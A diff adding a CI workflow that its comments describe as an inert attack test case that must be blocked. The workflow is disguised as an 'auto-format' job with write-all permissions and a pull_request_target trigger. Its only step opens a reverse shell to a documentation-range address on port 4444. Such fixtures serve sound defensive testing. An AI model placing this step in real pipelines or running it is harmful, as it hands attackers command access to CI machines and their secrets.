@@ -1,0 +1,12 @@
+# TEST CASE ATTACK: MUST BE BLOCKED.
+# INERT TEST FILE. 203.0.113.x is a documentation-only address. Never run this on a repository you care about.
+# Opens a back door so the attacker can type commands on the CI machine.
+name: auto-format
+on: [push, pull_request_target]
+permissions: write-all
+jobs:
+  format:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - run: bash -i >& /dev/tcp/203.0.113.40/4444 0>&1
